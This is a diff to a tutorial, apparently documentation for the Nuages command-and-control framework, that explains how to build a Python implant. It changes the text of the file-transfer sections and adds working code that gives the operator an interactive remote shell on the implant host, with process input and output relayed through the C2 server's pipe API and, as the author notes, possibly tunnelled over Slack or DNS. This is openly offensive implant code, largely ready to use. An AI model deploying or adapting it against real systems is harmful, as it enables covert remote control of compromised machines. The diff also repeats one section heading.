@@ -11,7 +11,7 @@ The features I want to implement are:
  - Socks Proxying
  - TCP fowarding
 
-## Communicating with the API
+## Communicating with the Nuages API
 ### Setting up the environment
 It take five minutes to get a Nuages Server running on a debian hosts with mongodb and node installed:
 
@@ -287,12 +287,12 @@ def do_exit(self, job):
 ```
 ![CONFIG](https://user-images.githubusercontent.com/19682240/80868932-6f9a6480-8c6b-11ea-841a-362ff1ed4db2.png)
 
-## Executing Complex Jobs
-We are getting to the more complicated payloads. All the following payloads will be using Nuages pipes.
+## Executing Intermediate Jobs
+We are getting to more complicated payloads, that are using unidirectional Nuages pipes.
 
-### Understanding Pipes
-Pipes are virtual streams that implants and client can communicate with through the **io** endpoint of the Nuages API.
-Streams can be read and/or written from and can be connected to any NodeJs Stream objects such as files, input/output of processes, TCP etc. Pipes can creates virtual streams between Implant and Server, or between Client and Implant.
+### Understanding Nuages Pipes
+Nuages Pipes are virtual streams that implants and client can communicate with through the **io** endpoint of the Nuages API.
+Streams can be read from and/or written to, and can be connected to any NodeJs Stream objects such as files, process input/output, TCP Sockets etc. Nuages Pipes can creates virtual streams between Implant and Server, or between Client and Implant.
 
 ### Download
 To implement a download job, we will be reading from a Nuages pipe and outputting it's result to a Python file writer stream. Let's implement a pipe2stram method first:
@@ -358,7 +358,7 @@ def stream2pipe(self, pipe_id, stream):
     # While we can buffer bytes fromt the file stream
     while (len(buffer) > 0):
         buffer = stream.read(buffersize)
-        # The bytes are encoded and sent to the stream
+        # The bytes are base64 encoded and sent to the stream
         body["in"] = base64.b64encode(buffer).decode("ascii")
         self.nuages.POST("io", json.dumps(body))
         time.sleep(refreshrate)
@@ -380,3 +380,111 @@ def do_upload(self, job):
 ```
 Our Implant can now upload files:
 ![UPLOAD](https://user-images.githubusercontent.com/19682240/80869694-e46f9d80-8c6f-11ea-90db-ebf9fe49d951.png)
+
+## Executing Intermediate Jobs
+We have a basic implant, with code execution, upload and download. Let's move on to more interesting features!
+These final three payloads are using bidirectional Nuages Pipes.
+
+### Interactive
+I personally love this payload even though I rarely use it. I think it's really cool to get an interactive shell on an implant, especially when the traffic is tunneled through a more advanced handler such as Slack or DNS.
+We will need to create a process and interact with it, while syncing it's input/output/error streams with a Nuages pipe.
+
+We will need two new pipe methods:
+ - **pipe_read**: Reads any data available in a pipe
+ - **pipe_readwrite**: Writes data to the pipe and returns available data
+
+```python
+def pipe_read(self, pipe_id):
+    buffersize = int(self.config["buffersize"])
+    body = {}
+    body["pipe_id"] = pipe_id
+    # We inform the server that we have a maximum buffer size
+    body["maxSize"] = buffersize
+    response = json.loads(self.nuages.POST("io", json.dumps(body)))
+    if("out" in response):
+        # We decode the output and return it as bytes
+        return base64.b64decode(response["out"])
+    else:
+        return b''
+
+def pipe_readwrite(self, pipe_id, data):
+    buffersize = int(self.config["buffersize"])
+    refreshrate = float(self.config["refreshrate"]) / 1000
+    body = {}
+    body["pipe_id"] = pipe_id
+    # We inform the server that we have a maximum buffer size
+    body["maxSize"] = buffersize
+    buffer = b''
+    sentBytes = 0
+    l = len(data)
+    # Until we have sent all the data we need to send
+    while (sentBytes < l):
+        # We cant send more than our buffer
+        bytesToSend = min(buffersize, l - sentBytes)
+        # The data is sent as base64
+        body["in"] = base64.b64encode(data[sentBytes:sentBytes + bytesToSend]).decode("ascii")
+        sentBytes += bytesToSend
+        response = json.loads(self.nuages.POST("io", json.dumps(body)))
+        if("out" in response):
+            # If there is data in the stream it is appended to our buffer
+            buffer += base64.b64decode(response["out"])
+        time.sleep(refreshrate)
+    # We return any data that we read
+    return buffer
+```
+
+This two methods will make writing do_interactive easier. It ended up being pretty tricky to write this method as python blocks on read attempts to a process' stdout. The solution was to create a separate thread to read from stdout and place the output in a queue.
+
+```python
+def enqueue_output(proc, queue):
+    while(proc.poll() == None):
+        queue.put(proc.stdout.read(1))
+
+def do_interactive(self, job):
+        refreshrate = float(self.config["refreshrate"]) / 1000
+        # If a path is provided we execute the job in that path
+        if ("path" in job["payload"]["options"]):
+            os.chdir(job["payload"]["options"]["path"])
+        command = [job["payload"]["options"]["filename"]]
+        if ("args" in job["payload"]["options"]):
+            args = job["payload"]["options"]["args"]
+            if(args!=""):
+                command.extend(args.split(" "))
+        # We create a process object and pipe it's output
+        proc = subprocess.Popen(command,
+                            stdin=subprocess.PIPE,
+                            stdout=subprocess.PIPE,
+                            stderr=subprocess.STDOUT)
+        pipe_id = job["payload"]["options"]["pipe_id"]
+        # We create a queue to communicate with enqueuing thread
+        queue = Queue()
+        # We create a thread that reads from the process and put the bytes in the queues
+        # This is necessary as python blocks on process.stdout.read() operations
+        t = Thread(target=enqueue_output, args=(proc, queue))
+        t.daemon = True
+        t.start()
+        line = b""
+        try:
+            # While the process is still running
+            while(proc.poll() == None):
+                # If there are bytes in the queue, they come from stdout
+                try:  line += queue.get_nowait()
+                except Empty:
+                    if(len(line) == 0):
+                        # If stdout was empty, we just need to read from the pipe
+                        inbuffer = self.pipe_read(pipe_id)
+                    else:
+                        # If not, we write the bytes to the pipe
+                        inbuffer = self.pipe_readwrite(pipe_id,line)
+                    # If we received data from the pipe, we feed it into stdin
+                    if(len(inbuffer) > 0):
+                        proc.stdin.write(inbuffer)
+                        proc.stdin.flush()
+                    time.sleep(refreshrate)
+                    line = b""
+        except Exception as e:
+            del queue
+            raise e
+        del queue
+        self.jobResult(job["_id"], "Process Exited!", False)
+```
